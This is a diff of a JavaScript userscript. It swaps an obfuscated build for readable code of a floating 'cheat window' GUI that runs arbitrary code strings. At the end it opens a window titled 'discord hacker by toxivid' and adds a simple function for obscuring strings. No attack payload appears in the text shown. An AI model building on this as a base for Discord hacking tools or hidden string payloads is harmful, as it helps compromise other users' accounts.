@@ -1,763 +1,190 @@
-function _0x37d4(_0x4ebd01, _0x29d5cb) {
-    const _0x4789be = _0x2aa6();
-    return _0x37d4 = function(_0x1abad6, _0x394b79) {
-        _0x1abad6 = _0x1abad6 - (-0x314 + -0x1 * -0x434 + -0x2 * 0xc);
-        let _0x1b45c6 = _0x4789be[_0x1abad6];
-        return _0x1b45c6;
-    }, _0x37d4(_0x4ebd01, _0x29d5cb);
+(function(){
+  if (window.__cheat_windows_v5_installed) {
+    console.warn("createwindow v5 already installed (reinstalling).");
+  }
+  window.__cheat_windows_v5_installed = true;
+
+  const STYLE_ID = "__cheat_window_v5_styles";
+  if (!document.getElementById(STYLE_ID)) {
+    const s = document.createElement("style");
+    s.id = STYLE_ID;
+    s.textContent = `
+      .cw-window{position:fixed;background:#0f0f10;color:#e9e9e9;border:2px solid rgba(200,0,0,0.95);border-radius:8px;box-shadow:0 6px 30px rgba(0,0,0,0.7);overflow:hidden;user-select:none;z-index:2147483000;min-width:180px;min-height:120px;display:flex;flex-direction:column;}
+      .cw-titlebar{display:flex;justify-content:space-between;align-items:center;background:#151515;color:#ff6666;font-weight:bold;font-size:13px;padding:4px 6px;cursor:move;}
+      .cw-titlebar .cw-title{flex:1;text-align:center;pointer-events:none;}
+      .cw-titlebar .cw-btn{background:none;border:none;color:#ccc;cursor:pointer;font-size:16px;width:28px;height:24px;line-height:20px;text-align:center;border-radius:4px;}
+      .cw-titlebar .cw-btn:hover{background:#2a2a2a;color:#fff;}
+      .cw-topline{height:2px;background:linear-gradient(90deg, rgba(180,0,0,0.95), rgba(120,0,0,0.6));margin-left:12px;}
+      .cw-body{flex:1;display:flex;overflow:hidden;}
+      .cw-sidebar{width:120px;min-width:90px;max-width:180px;background:#1a1a1a;border-right:1px solid #333;display:flex;flex-direction:column;overflow-y:auto;gap:6px;padding:8px 6px;}
+      .cw-tabbtn{padding:10px 8px;font-size:14px;cursor:pointer;border-radius:6px;background:transparent;color:#ddd;text-align:left;width:calc(100% - 4px);border:1px solid rgba(255,255,255,0.03);outline:2px solid transparent;}
+      .cw-tabbtn:hover{background:rgba(255,255,255,0.02);}
+      .cw-tabbtn.active{background:rgba(200,0,0,0.14);color:#fff;font-weight:700;border-color:rgba(200,0,0,0.8);outline-color:rgba(200,0,0,0.35);}
+      .cw-content{flex:1;padding:8px;overflow:auto;min-height:40px;}
+      .cw-tabpanel{display:none;}
+      .cw-tabpanel.active{display:block;}
+      .cw-resizer{position:absolute;width:14px;height:14px;right:6px;bottom:6px;cursor:nwse-resize;background:linear-gradient(135deg, rgba(255,80,80,0.95), rgba(160,20,20,0.9));border-radius:3px;}
+      .cw-minimized{position:fixed;width:32px;height:32px;border-radius:6px;background:#111;border:2px solid #900;color:#fff;font-weight:bold;font-size:18px;display:flex;justify-content:center;align-items:center;cursor:move;z-index:2147483999;}
+      .cw-panel-button{display:block;width:100%;padding:10px 14px;margin:4px 0;border-radius:6px;background:#0d0d0d;color:#eee;border:1px solid rgba(255,255,255,0.04);cursor:pointer;user-select:none;text-align:center;box-sizing:border-box;}
+      .cw-panel-button:hover{transform:translateY(-1px);}
+      .cw-panel-button.primary{border-color:rgba(200,0,0,0.9);box-shadow:0 4px 12px rgba(200,0,0,0.06);}
+      .cw-toggle-row{display:flex;align-items:center;gap:8px;margin:8px 2px;}
+      .cw-toggle-label{flex:1;font-size:13px;color:#e6e6e6;}
+      .cw-toggle-btn{width:46px;height:24px;border-radius:12px;background:#191919;border:1px solid rgba(255,255,255,0.04);cursor:pointer;display:flex;align-items:center;padding:2px;box-sizing:border-box;}
+      .cw-toggle-knob{width:18px;height:18px;border-radius:50%;background:#0d0d0d;transition:transform 0.12s ease;border:1px solid rgba(255,255,255,0.05);}
+      .cw-toggle-on{background:linear-gradient(90deg, rgba(200,0,0,0.95), rgba(150,0,0,0.9));}
+      .cw-toggle-on .cw-toggle-knob{transform:translateX(22px);background:#fff;border-color:rgba(255,255,255,0.8);}
+      .cw-checkbox{width:20px;height:20px;cursor:pointer;border-radius:4px;background:#0f0f10;border:2px solid #222;position:relative;overflow:hidden;flex-shrink:0;box-sizing:border-box;display:inline-block;transition:transform 0.12s;}
+      .cw-checkbox .box-fill{position:absolute;left:0;top:0;height:100%;width:100%;transform:scaleX(0);transform-origin:left center;transition:transform 0.18s cubic-bezier(.2,.9,.2,1);background:linear-gradient(135deg,#ff6666,#b20000);}
+      .cw-checkbox.checked .box-fill{ transform:scaleX(1); }
+      .cw-checkbox.checked{ transform:scale(1.06); }
+      .cw-notifications{position:absolute;bottom:8px;right:8px;display:flex;flex-direction:column;align-items:flex-end;gap:6px;pointer-events:none;}
+      .cw-note{min-width:180px;max-width:260px;background:#1b1b1b;border:1px solid #700;color:#eee;border-radius:6px;box-shadow:0 3px 12px rgba(0,0,0,0.5);padding:8px 10px;font-size:13px;transform:translateX(120%);transition:transform 0.35s ease;}
+      .cw-note.show{transform:translateX(0);}
+      .cw-note-title{font-weight:bold;margin-bottom:4px;font-size:13px;color:#ff6666;}
+      .cw-note-text{font-size:12px;color:#ccc;}
+    `;
+    document.head.appendChild(s);
+  }
+
+  function bringToFront(el) {
+    const all = [...document.querySelectorAll("body *")];
+    const maxZ = all.map(n=>parseInt(getComputedStyle(n).zIndex||0,10)).filter(n=>!Number.isNaN(n)).reduce((a,b)=>Math.max(a,b),0);
+    el.style.zIndex = (maxZ+1);
+  }
+
+  function runUserCode(fn, ev) {
+    if (!fn) return;
+    if (typeof fn === "function") try { fn(ev); } catch (err) { console.error("User function error:", err); }
+    else if (typeof fn === "string") try { (new Function(fn))(); } catch (err) { console.error("User code string error:", err); }
+    else console.warn("Unsupported handler type:", fn);
+  }
+
+  window.createwindow = function(name="Window", w=500, h=300){
+    const win = document.createElement("div");
+    win.className="cw-window";
+    win.style.width=Math.max(180, Number(w)||500)+"px";
+    win.style.height=Math.max(120, Number(h)||300)+"px";
+    win.style.left=`calc(50% - ${parseInt(win.style.width)/2}px)`;
+    win.style.top=`calc(50% - ${parseInt(win.style.height)/2}px)`;
+    win.style.position="fixed";
+
+    const titlebar=document.createElement("div");
+    titlebar.className="cw-titlebar";
+    const minBtn=document.createElement("button"); minBtn.className="cw-btn"; minBtn.textContent="–";
+    const titleEl=document.createElement("div"); titleEl.className="cw-title"; titleEl.textContent=name;
+    const closeBtn=document.createElement("button"); closeBtn.className="cw-btn"; closeBtn.textContent="×";
+    titlebar.append(minBtn, titleEl, closeBtn); win.appendChild(titlebar);
+
+    const topline=document.createElement("div"); topline.className="cw-topline"; win.appendChild(topline);
+    const body=document.createElement("div"); body.className="cw-body";
+    const sidebar=document.createElement("div"); sidebar.className="cw-sidebar";
+    const content=document.createElement("div"); content.className="cw-content";
+    body.append(sidebar, content); win.appendChild(body);
+
+    const notifArea=document.createElement("div"); notifArea.className="cw-notifications"; win.appendChild(notifArea);
+
+    const resizer=document.createElement("div"); resizer.className="cw-resizer"; win.appendChild(resizer);
+    document.body.appendChild(win);
+
+    (function(){let d=false,ox=0,oy=0;titlebar.addEventListener("mousedown",e=>{d=true;const r=win.getBoundingClientRect();ox=e.clientX-r.left;oy=e.clientY-r.top;bringToFront(win);document.body.style.userSelect="none";});window.addEventListener("mousemove",e=>{if(!d)return;win.style.left=(e.clientX-ox)+"px";win.style.top=(e.clientY-oy)+"px";});window.addEventListener("mouseup",()=>{d=false;document.body.style.userSelect="";});})();
+    (function(){let r=false,sx=0,sy=0,sw=0,sh=0;resizer.addEventListener("mousedown",e=>{r=true;sx=e.clientX;sy=e.clientY;sw=win.offsetWidth;sh=win.offsetHeight;document.body.style.userSelect="none";e.preventDefault&&e.preventDefault();});window.addEventListener("mousemove",e=>{if(!r)return;win.style.width=Math.max(180,sw+(e.clientX-sx))+"px";win.style.height=Math.max(120,sh+(e.clientY-sy))+"px";});window.addEventListener("mouseup",()=>{r=false;document.body.style.userSelect="";});})();
+
+    closeBtn.addEventListener("click",()=>win.remove());
+    minBtn.addEventListener("click",()=>{
+      const rect=win.getBoundingClientRect();
+      const mini=document.createElement("div"); mini.className="cw-minimized"; mini.textContent="+"; mini.style.left=rect.left+"px"; mini.style.top=rect.top+"px";
+      document.body.appendChild(mini); win.style.display="none";
+      let d=false,ox=0,oy=0;
+      mini.addEventListener("mousedown",e=>{d=true;ox=e.clientX-mini.offsetLeft;oy=e.clientY-mini.offsetTop;bringToFront(mini);e.preventDefault&&e.preventDefault();});
+      window.addEventListener("mousemove",e=>{if(!d)return;mini.style.left=(e.clientX-ox)+"px";mini.style.top=(e.clientY-oy)+"px";});
+      window.addEventListener("mouseup",()=>{d=false;});
+      mini.addEventListener("dblclick",()=>{win.style.display="";mini.remove();});
+    });
+
+    const tabs=[]; let active=-1;
+    function activate(i){if(i<0||i>=tabs.length)return;tabs.forEach((t,j)=>{t.btn.classList.toggle("active",i===j);t.panel.classList.toggle("active",i===j);});active=i;}
+
+    function createtab(tabName="Tab"){
+      const idx=tabs.length;
+      const btn=document.createElement("button"); btn.className="cw-tabbtn"; btn.textContent=tabName; sidebar.appendChild(btn);
+      const panel=document.createElement("div"); panel.className="cw-tabpanel"; content.appendChild(panel);
+      btn.addEventListener("click",()=>activate(idx));
+      const tabObj={name:tabName,btn,panel}; tabs.push(tabObj); if(tabs.length===1)activate(0); else activate(idx);
+
+      return {
+        index:idx,name:tabName,panelEl:panel,buttonEl:btn,setActive(){activate(idx);return this;},
+        append(n){if(typeof n==="string")panel.insertAdjacentHTML("beforeend",n);else if(n instanceof Node)panel.appendChild(n);return this;},
+        createbutton(l="btn",fn=()=>{}){ const b=document.createElement("div"); b.className="cw-panel-button primary"; b.textContent=l; b.addEventListener("click", e=>runUserCode(fn,e)); panel.appendChild(b); return b; },
+        createtoggle(label="toggle",fn=()=>{}){
+          const row=document.createElement("div"); row.className="cw-toggle-row";
+          const lbl=document.createElement("div"); lbl.className="cw-toggle-label"; lbl.textContent=label;
+          const toggleBtn=document.createElement("div"); toggleBtn.className="cw-toggle-btn";
+          const knob=document.createElement("div"); knob.className="cw-toggle-knob"; toggleBtn.appendChild(knob); row.append(lbl,toggleBtn); panel.appendChild(row);
+          let enabled=false; let timerId=null;
+          function scheduleLoop(){if(!enabled)return;try{runUserCode(fn);}catch(e){console.error("Toggle loop error:",e);}timerId=setTimeout(scheduleLoop,8);}
+          toggleBtn.addEventListener("click",()=>{enabled=!enabled; toggleBtn.classList.toggle("cw-toggle-on",enabled); if(enabled){if(timerId){clearTimeout(timerId);timerId=null;}scheduleLoop();}else{if(timerId){clearTimeout(timerId);timerId=null;}}});
+          return {el:row,isOn(){return enabled;},setOn(s){if(s&&!enabled)toggleBtn.click();else if(!s&&enabled)toggleBtn.click();return this;},stop(){if(timerId){clearTimeout(timerId);timerId=null;}enabled=false;toggleBtn.classList.remove("cw-toggle-on");return this;}};
+        },
+        createswitch(label="switch",offFn=()=>{},onFn=()=>{}){
+          const row=document.createElement("div"); row.className="cw-toggle-row";
+          const lbl=document.createElement("div"); row.className="cw-toggle-label"; lbl.textContent=label;
+          const box=document.createElement("div"); box.className="cw-checkbox";
+          const fill=document.createElement("div"); fill.className="box-fill"; box.appendChild(fill);
+          row.append(lbl,box); panel.appendChild(row);
+          let state=false; let animTimer=null; const ANIM_MS=180;
+          function setState(newState){ state=Boolean(newState); box.classList.toggle("checked",state); if(animTimer){clearTimeout(animTimer); animTimer=null;} const fn=state?onFn:offFn; animTimer=setTimeout(()=>{runUserCode(fn); animTimer=null;}, ANIM_MS);}
+          box.addEventListener("click",()=>{setState(!state);});
+          return {el:row,isOn(){return state;},set(b){if(Boolean(b)!==state)setState(Boolean(b));return this;}};
+        }
+      };
+    }
+
+    function notification(duration,title,text){
+      const note=document.createElement("div");
+      note.className="cw-note";
+      note.innerHTML=`<div class="cw-note-title">${title}</div><div class="cw-note-text">${text}</div>`;
+      notifArea.appendChild(note);
+      requestAnimationFrame(()=>note.classList.add("show"));
+      setTimeout(()=>{note.classList.remove("show");setTimeout(()=>note.remove(),350);},duration*1000);
+    }
+
+    bringToFront(win);
+    return {el:win,titleEl:titleEl,createtab,notification};
+  };
+
+  console.info("createwindow v5 ready");
+})();
+
+let gui = createwindow("discord hacker by toxivid", 400, 400);
+let tab = gui.createtab("code error")
+function encryptstring(text) {
+  let transformed = '';
+
+  for (let char of text) {
+    if (/[a-zA-Z]/.test(char)) {
+      const base = char === char.toUpperCase() ? 'A'.charCodeAt(0) : 'a'.charCodeAt(0);
+      const shifted = String.fromCharCode((char.charCodeAt(0) - base + 2) % 26 + base);
+      transformed += shifted;
+    } 
+    else if (/[0-9]/.test(char)) {
+      const newNum = (parseInt(char) + 2) % 10;
+      transformed += newNum.toString();
+    }
+    else if (char === '.') transformed += '#';
+    else if (char === '_') transformed += '+';
+    else if (char === '-') transformed += '$';
+    else {
+      transformed += char;
+    }
+  }
+  const reversed = transformed.split('').reverse().join('');
+  return reversed;
 }
-const _0x6ac257 = _0x37d4;
-(function(_0x3f921b, _0x170a12) {
-    const _0x11aa4c = _0x37d4,
-        _0x3efb27 = _0x3f921b();
-    while (!![]) {
-        try {
-            const _0x4fb698 = parseInt(_0x11aa4c(0x2ce)) / (-0x65a + 0x1973 * -0x1 + -0x54d * -0x6) + -parseInt(_0x11aa4c(0x17c)) / (0x2 * -0xa47 + 0x215a + -0xcca) + -parseInt(_0x11aa4c(0x2ca)) / (-0xaf4 * -0x3 + 0x2dc * -0x3 + -0x1845) + parseInt(_0x11aa4c(0x3de)) / (0x2b * 0xa4 + -0x87e + 0x130a * -0x1) + -parseInt(_0x11aa4c(0x13d)) / (0xa * 0x223 + 0x1 * 0x21cf + -0x3728) + -parseInt(_0x11aa4c(0x33d)) / (-0x763 * -0x4 + 0x1 * -0x766 + -0x1620) + -parseInt(_0x11aa4c(0x2db)) / (-0x17c0 + 0x8 * 0x211 + 0x1 * 0x73f) * (-parseInt(_0x11aa4c(0x117)) / (-0x24e4 + 0x9 * 0x43a + -0x11e));
-            if (_0x4fb698 === _0x170a12) break;
-            else _0x3efb27['push'](_0x3efb27['shift']());
-        } catch (_0x5b5dae) {
-            _0x3efb27['push'](_0x3efb27['shift']());
-        }
-    }
-}(_0x2aa6, -0x38ba2 + -0x6683e + 0x3 * 0x4b493), (function() {
-    const _0x511994 = _0x37d4,
-        _0x3a6f3a = {
-            'LOEyK': _0x511994(0x3a2),
-            'zNhLB': function(_0x4fd907, _0x1e1332) {
-                return _0x4fd907 + _0x1e1332;
-            },
-            'AavCH': function(_0x311d1b, _0x2ea514) {
-                return _0x311d1b === _0x2ea514;
-            },
-            'cRRYo': _0x511994(0x199),
-            'DDxLU': function(_0x249094, _0x4ed4f4) {
-                return _0x249094(_0x4ed4f4);
-            },
-            'IUuAe': _0x511994(0x118) + _0x511994(0x3a7),
-            'VmLlp': function(_0x36514c, _0x53de07) {
-                return _0x36514c === _0x53de07;
-            },
-            'OiYyb': _0x511994(0x19c),
-            'EEMzu': _0x511994(0x241) + _0x511994(0x2b5) + _0x511994(0x354),
-            'JNWpQ': _0x511994(0x191) + _0x511994(0x127) + _0x511994(0x12b),
-            'InaIW': function(_0x84d23, _0x221c67) {
-                return _0x84d23 - _0x221c67;
-            },
-            'PnXAJ': _0x511994(0x158),
-            'Tqcyl': function(_0x7f2702, _0x6e1e84) {
-                return _0x7f2702 + _0x6e1e84;
-            },
-            'VRVln': function(_0x1fe06f, _0x1d2d5c) {
-                return _0x1fe06f - _0x1d2d5c;
-            },
-            'AdxoW': _0x511994(0x357),
-            'uLFff': _0x511994(0x140),
-            'YGVpC': _0x511994(0x1e0),
-            'xmvnw': _0x511994(0x2fa) + _0x511994(0x194),
-            'UIYvr': function(_0x45aced, _0x59c642) {
-                return _0x45aced + _0x59c642;
-            },
-            'yscvS': function(_0x40b834, _0x38e44e) {
-                return _0x40b834 + _0x38e44e;
-            },
-            'kEvdL': _0x511994(0x34b),
-            'lfLLA': function(_0x1191c8, _0x33f218) {
-                return _0x1191c8 - _0x33f218;
-            },
-            'RwXQB': _0x511994(0x1c1),
-            'YsBTW': _0x511994(0x255) + 'ed',
-            'shNLL': function(_0x520fb8, _0x460dfb) {
-                return _0x520fb8 + _0x460dfb;
-            },
-            'Qbsgt': function(_0x5401ca, _0x783964) {
-                return _0x5401ca + _0x783964;
-            },
-            'fGPlH': _0x511994(0x1b2),
-            'BFjBO': _0x511994(0x287),
-            'hDSuF': function(_0x319752, _0x2eaee0) {
-                return _0x319752 instanceof _0x2eaee0;
-            },
-            'jeCpb': _0x511994(0x2f0) + _0x511994(0x16f) + _0x511994(0x2a2),
-            'RmLiM': _0x511994(0x281),
-            'udOvp': _0x511994(0x345) + 'on',
-            'yNkkC': function(_0x45a8ab) {
-                return _0x45a8ab();
-            },
-            'qHKXu': function(_0x474af1, _0x106551) {
-                return _0x474af1 && _0x106551;
-            },
-            'lPDBi': function(_0x3c1a49, _0x3673d7) {
-                return _0x3c1a49 && _0x3673d7;
-            },
-            'EVzNo': _0x511994(0x215) + _0x511994(0x2a1),
-            'OQIHn': function(_0x43e10c, _0x5b548d, _0x249640) {
-                return _0x43e10c(_0x5b548d, _0x249640);
-            },
-            'WNekh': function(_0x175b07, _0x32541b) {
-                return _0x175b07(_0x32541b);
-            },
-            'PYrHe': _0x511994(0x345) + _0x511994(0x3ca),
-            'vWWgV': _0x511994(0x345) + _0x511994(0x1bd),
-            'WHfvC': _0x511994(0x345) + _0x511994(0x201),
-            'MVpUk': _0x511994(0x345) + _0x511994(0x25a),
-            'fkmpG': _0x511994(0x16e),
-            'tRKwm': function(_0x22d5a5, _0x121fc5, _0xfdceeb) {
-                return _0x22d5a5(_0x121fc5, _0xfdceeb);
-            },
-            'KcWEU': function(_0x520cd9, _0x520021) {
-                return _0x520cd9 !== _0x520021;
-            },
-            'lAFzD': function(_0x2b1207, _0x5e1fcc) {
-                return _0x2b1207(_0x5e1fcc);
-            },
-            'VJxYw': _0x511994(0x20e),
-            'zmfXj': _0x511994(0x39f),
-            'qtuLd': _0x511994(0x1eb) + 'l',
-            'zNBPD': function(_0x507d29, _0x7b0060) {
-                return _0x507d29 === _0x7b0060;
-            },
-            'UJNum': function(_0x3ba4cf, _0xf40d1) {
-                return _0x3ba4cf(_0xf40d1);
-            },
-            'Axddt': function(_0x518f5e, _0x1d2473) {
-                return _0x518f5e - _0x1d2473;
-            },
-            'AlhkN': function(_0x55194f, _0x2ea03a) {
-                return _0x55194f - _0x2ea03a;
-            },
-            'OZJqP': _0x511994(0x1c9),
-            'fxeyT': function(_0x1ebed1, _0x155000) {
-                return _0x1ebed1 === _0x155000;
-            },
-            'rjtJH': function(_0x3fab6d, _0xa5301f) {
-                return _0x3fab6d < _0xa5301f;
-            },
-            'kvBqP': function(_0x3df6bc, _0x3acc13) {
-                return _0x3df6bc >= _0x3acc13;
-            },
-            'gCHYW': _0x511994(0x3cb) + 'x',
-            'PkXkW': _0x511994(0x2ee),
-            'MEIII': _0x511994(0x29e),
-            'PWnsM': _0x511994(0x245),
-            'rzeZP': function(_0x380e68, _0x24549c) {
-                return _0x380e68(_0x24549c);
-            },
-            'VORml': function(_0x35babb, _0x142c4b) {
-                return _0x35babb * _0x142c4b;
-            },
-            'hozMQ': _0x511994(0x222),
-            'YuNZm': function(_0x29d9fc, _0x1d82d8) {
-                return _0x29d9fc + _0x1d82d8;
-            },
-            'OrxaQ': function(_0x48db0e, _0x1ac0ee) {
-                return _0x48db0e + _0x1ac0ee;
-            },
-            'nypIp': function(_0x2059ab, _0x456082) {
-                return _0x2059ab / _0x456082;
-            },
-            'Eesnk': function(_0x4cdbca, _0x1ff33f) {
-                return _0x4cdbca(_0x1ff33f);
-            },
-            'QVOjw': _0x511994(0x2ae),
-            'rjcse': _0x511994(0x132) + 'r',
-            'Loxoa': _0x511994(0x18d),
-            'kXDhn': _0x511994(0x15b),
-            'HoxKU': _0x511994(0x15e),
-            'TdqBb': _0x511994(0x234),
-            'NGnsc': _0x511994(0x266),
-            'XjWCj': _0x511994(0x18e),
-            'teTdn': _0x511994(0x2ad) + _0x511994(0x2f9),
-            'ibyYv': _0x511994(0x327),
-            'SCZaF': function(_0x2ac21e, _0x245d68) {
-                return _0x2ac21e(_0x245d68);
-            },
-            'nkEQI': _0x511994(0x1ec) + _0x511994(0x395) + _0x511994(0x17f) + _0x511994(0x1bf) + _0x511994(0x25d),
-            'Iorts': _0x511994(0x35f) + _0x511994(0x2e4) + _0x511994(0x196),
-            'LJRmV': _0x511994(0x37b),
-            'mDLhA': _0x511994(0x1ec) + _0x511994(0x204) + 'y'
-        };
-    window[_0x511994(0x35f) + _0x511994(0x259) + _0x511994(0x347)] && console[_0x511994(0x1e2)](_0x3a6f3a[_0x511994(0x243)]);
-    window[_0x511994(0x35f) + _0x511994(0x259) + _0x511994(0x347)] = !![];
-    const _0x4eb3b2 = _0x3a6f3a[_0x511994(0x3c6)];
-    if (!document[_0x511994(0x15d) + _0x511994(0x165)](_0x4eb3b2)) {
-        const _0x659307 = document[_0x511994(0x26d) + _0x511994(0x166)](_0x3a6f3a[_0x511994(0x1b5)]);
-        _0x659307['id'] = _0x4eb3b2, _0x659307[_0x511994(0x244) + 't'] = _0x511994(0x2a3) + _0x511994(0x2b7) + _0x511994(0x386) + _0x511994(0x2ef) + _0x511994(0x109) + _0x511994(0x237) + _0x511994(0x1d8) + _0x511994(0x19a) + _0x511994(0x34f) + _0x511994(0x2a9) + _0x511994(0x242) + _0x511994(0x1b7) + _0x511994(0x12f) + _0x511994(0x2e3) + _0x511994(0x16c) + _0x511994(0x2f3) + _0x511994(0x125) + _0x511994(0x335) + _0x511994(0x1ac) + _0x511994(0x3b5) + _0x511994(0x252) + _0x511994(0x33c) + _0x511994(0x358) + _0x511994(0x184) + _0x511994(0x22d) + _0x511994(0x278) + _0x511994(0x375) + _0x511994(0x13c) + _0x511994(0x27f) + _0x511994(0x205) + _0x511994(0x17b) + _0x511994(0x21e) + _0x511994(0x2bb) + _0x511994(0x30a) + _0x511994(0x223) + _0x511994(0x183) + _0x511994(0x1ab) + _0x511994(0x150) + _0x511994(0x282) + _0x511994(0x307) + _0x511994(0x3bd) + _0x511994(0x38e) + _0x511994(0x1a4) + _0x511994(0x123) + _0x511994(0x25f) + _0x511994(0x3a0) + _0x511994(0x226) + _0x511994(0x12e) + _0x511994(0x240) + _0x511994(0x175) + _0x511994(0x20b) + _0x511994(0x39e) + _0x511994(0x3ae) + _0x511994(0x27b) + _0x511994(0x267) + _0x511994(0x2c4) + _0x511994(0x1c2) + _0x511994(0x2dd) + _0x511994(0x294) + _0x511994(0x332) + _0x511994(0x301) + _0x511994(0x33b) + _0x511994(0x2b9) + _0x511994(0x2e1) + _0x511994(0x2df) + _0x511994(0x254) + _0x511994(0x366) + _0x511994(0x3a9) + _0x511994(0x141) + _0x511994(0x2e7) + _0x511994(0x179) + _0x511994(0x226) + _0x511994(0x3d9) + _0x511994(0x2f7) + _0x511994(0x1c2) + _0x511994(0x35d) + _0x511994(0x230) + _0x511994(0x2a3) + _0x511994(0x11c) + _0x511994(0x218) + _0x511994(0x326) + _0x511994(0x19d) + _0x511994(0x2d8) + _0x511994(0x303) + _0x511994(0x1d1) + _0x511994(0x131) + _0x511994(0x272) + _0x511994(0x297) + _0x511994(0x325) + _0x511994(0x27b) + _0x511994(0x336) + _0x511994(0x162) + _0x511994(0x2d5) + _0x511994(0x1ae) + _0x511994(0x21b) + _0x511994(0x3c0) + _0x511994(0x333) + _0x511994(0x1f2) + _0x511994(0x3e4) + _0x511994(0x2aa) + (_0x511994(0x231) + _0x511994(0x10a) + _0x511994(0x2fd) + _0x511994(0x120) + _0x511994(0x260) + _0x511994(0x34a) + _0x511994(0x278) + _0x511994(0x375) + _0x511994(0x27c) + _0x511994(0x25c) + _0x511994(0x1a3) + _0x511994(0x111) + _0x511994(0x3dd) + _0x511994(0x27f) + _0x511994(0x279) + _0x511994(0x3e0) + _0x511994(0x35e) + _0x511994(0x15a) + _0x511994(0x321) + _0x511994(0x3e6) + _0x511994(0x32b) + _0x511994(0x3c9) + _0x511994(0x15c) + _0x511994(0x37f) + _0x511994(0x14e) + _0x511994(0x39c) + _0x511994(0x283) + _0x511994(0x353) + _0x511994(0x1da) + _0x511994(0x2d7) + _0x511994(0x3b3) + _0x511994(0x14d) + _0x511994(0x160) + _0x511994(0x35a) + _0x511994(0x1d0) + _0x511994(0x1c3) + _0x511994(0x3c4) + _0x511994(0x1e9) + _0x511994(0x326) + _0x511994(0x2d3) + _0x511994(0x1ed) + _0x511994(0x30b) + _0x511994(0x31f) + _0x511994(0x344) + _0x511994(0x326) + _0x511994(0x2d2) + _0x511994(0x169) + _0x511994(0x373) + _0x511994(0x28b) + _0x511994(0x2c0) + _0x511994(0x11a) + _0x511994(0x393) + _0x511994(0x331) + _0x511994(0x19e) + _0x511994(0x384) + _0x511994(0x3c2) + _0x511994(0x163) + _0x511994(0x18e) + _0x511994(0x26e) + _0x511994(0x396) + _0x511994(0x214) + _0x511994(0x356) + _0x511994(0x3cd) + _0x511994(0x27b) + _0x511994(0x12a) + _0x511994(0x24e) + _0x511994(0x13a) + _0x511994(0x3ac) + _0x511994(0x20d) + _0x511994(0x378) + _0x511994(0x31e) + _0x511994(0x324) + _0x511994(0x374) + _0x511994(0x2de) + _0x511994(0x308) + _0x511994(0x37e) + _0x511994(0x322) + _0x511994(0x2ec) + _0x511994(0x364) + _0x511994(0x156) + _0x511994(0x3ce) + _0x511994(0x147) + _0x511994(0x11f) + _0x511994(0x1ea) + _0x511994(0x352) + _0x511994(0x365) + _0x511994(0x131) + _0x511994(0x213) + _0x511994(0x22c) + _0x511994(0x296) + _0x511994(0x3cc) + _0x511994(0x334) + _0x511994(0x1d2) + _0x511994(0x146) + _0x511994(0x1d6) + _0x511994(0x3cf) + _0x511994(0x37a) + _0x511994(0x1f3) + _0x511994(0x1ab) + _0x511994(0x291)) + (_0x511994(0x23c) + _0x511994(0x383) + _0x511994(0x1cd) + _0x511994(0x316) + _0x511994(0x10f) + _0x511994(0x3ab) + _0x511994(0x12c) + _0x511994(0x10d) + _0x511994(0x313) + _0x511994(0x110) + _0x511994(0x2af) + _0x511994(0x251) + _0x511994(0x3e2) + _0x511994(0x114) + _0x511994(0x31d) + _0x511994(0x27f) + _0x511994(0x309) + _0x511994(0x32c) + _0x511994(0x368) + _0x511994(0x2b0) + _0x511994(0x3db) + _0x511994(0x2f2) + _0x511994(0x26f) + _0x511994(0x1d7) + _0x511994(0x394) + _0x511994(0x126) + _0x511994(0x3a8) + _0x511994(0x159) + _0x511994(0x186) + _0x511994(0x398) + _0x511994(0x112) + _0x511994(0x311) + _0x511994(0x39d) + _0x511994(0x135) + _0x511994(0x2f4) + _0x511994(0x1f0) + _0x511994(0x2a7) + _0x511994(0x208) + _0x511994(0x261) + _0x511994(0x2a3) + _0x511994(0x27a) + _0x511994(0x176) + _0x511994(0x3a6) + _0x511994(0x2cb) + _0x511994(0x39b) + _0x511994(0x206) + _0x511994(0x256) + _0x511994(0x286) + _0x511994(0x1b3) + _0x511994(0x236) + _0x511994(0x372) + _0x511994(0x207) + _0x511994(0x34c) + _0x511994(0x1c0) + _0x511994(0x145) + _0x511994(0x1fc) + _0x511994(0x1b9) + _0x511994(0x1b4) + _0x511994(0x2d6) + _0x511994(0x2af) + _0x511994(0x212) + _0x511994(0x14f) + _0x511994(0x2eb) + _0x511994(0x27b) + _0x511994(0x2c5) + _0x511994(0x38d) + _0x511994(0x1dc) + _0x511994(0x1df) + _0x511994(0x3d5) + _0x511994(0x163) + _0x511994(0x345) + _0x511994(0x3af) + _0x511994(0x2e8) + _0x511994(0x2bd) + _0x511994(0x1ff) + _0x511994(0x31c) + _0x511994(0x23f) + _0x511994(0x3ad) + _0x511994(0x2d7) + _0x511994(0x3b3) + _0x511994(0x14d) + _0x511994(0x12d) + _0x511994(0x346) + _0x511994(0x1e3) + _0x511994(0x192) + _0x511994(0x32f) + _0x511994(0x22a) + _0x511994(0x217) + _0x511994(0x249) + _0x511994(0x119) + _0x511994(0x232) + _0x511994(0x20c) + _0x511994(0x36c) + _0x511994(0x320) + _0x511994(0x37a) + _0x511994(0x139) + _0x511994(0x1ab) + _0x511994(0x189) + _0x511994(0x34e) + _0x511994(0x30d)) + (_0x511994(0x3b4) + _0x511994(0x38f) + _0x511994(0x200) + _0x511994(0x342) + _0x511994(0x1cc) + _0x511994(0x1fc) + _0x511994(0x1b9) + _0x511994(0x30e) + _0x511994(0x3ba) + _0x511994(0x198) + _0x511994(0x32d) + _0x511994(0x28a) + _0x511994(0x113) + _0x511994(0x1fa) + _0x511994(0x1c7) + _0x511994(0x1f5) + _0x511994(0x1f6) + _0x511994(0x345) + _0x511994(0x38c) + _0x511994(0x13e) + _0x511994(0x3bc) + _0x511994(0x3bb) + _0x511994(0x2d1) + _0x511994(0x26a) + _0x511994(0x2d3) + _0x511994(0x1ed) + _0x511994(0x36d) + _0x511994(0x32e) + _0x511994(0x2d9) + _0x511994(0x382) + _0x511994(0x13b) + _0x511994(0x39d) + _0x511994(0x31a) + _0x511994(0x11d) + _0x511994(0x326) + _0x511994(0x2ab) + _0x511994(0x3e5) + _0x511994(0x1a8) + _0x511994(0x219) + _0x511994(0x2a8) + _0x511994(0x171) + _0x511994(0x1a6) + _0x511994(0x172) + _0x511994(0x2e2) + _0x511994(0x3da) + _0x511994(0x270) + _0x511994(0x177) + _0x511994(0x2cc) + _0x511994(0x144) + _0x511994(0x1a7) + _0x511994(0x2a3) + _0x511994(0x319) + _0x511994(0x2b3) + _0x511994(0x3b6) + _0x511994(0x187) + _0x511994(0x1a1) + _0x511994(0x2c8) + _0x511994(0x16b) + _0x511994(0x26b) + _0x511994(0x2e0) + _0x511994(0x137) + 